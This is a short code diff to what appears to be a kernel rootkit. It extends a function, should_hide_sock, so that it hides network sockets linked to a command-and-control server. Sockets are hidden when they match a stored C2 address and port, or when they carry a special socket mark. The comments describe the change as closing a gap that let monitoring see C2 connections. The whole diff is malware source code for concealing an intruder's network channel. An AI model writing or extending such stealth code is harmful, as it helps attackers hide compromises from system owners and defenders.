@@ -83,7 +83,6 @@ static notrace bool should_hide_sock(struct sock *sk)
         if (peer_is_c2 || peer_is_any)
             return true;
     }
-
     if (sk->sk_family == AF_INET) {
         if (is_hidden_ipv4(inet->inet_saddr) || is_hidden_ipv4(inet->inet_daddr))
             return true;
@@ -93,6 +92,22 @@ static notrace bool should_hide_sock(struct sock *sk)
         if (is_hidden_ipv6(&sk->sk_v6_rcv_saddr) || is_hidden_ipv6(&sk->sk_v6_daddr))
             return true;
     }
+
+    /* v8.11 (F14): match by dynamic C2 IP:port stored at trigger time.
+     * Covers ESTABLISHED transitions from softirq context where current->pid
+     * is not the C2 process and PID-based BPF hooks miss the event. */
+    if (sk->sk_family == AF_INET) {
+        u32 c2addr = READ_ONCE(nch_c2_daddr);
+        u16 c2port = READ_ONCE(nch_c2_dport);
+        if (c2addr && c2port &&
+            (inet->inet_daddr == c2addr || inet->inet_saddr == c2addr) &&
+            (inet->inet_dport == c2port || inet->inet_sport == c2port))
+            return true;
+    }
+
+    /* sk_mark set by trace.c:on_inet_sock_state at ESTABLISHED/CLOSE — fast path */
+    if (READ_ONCE(sk->sk_mark) == NCH_SK_MARK)
+        return true;
 
     return false;
 }
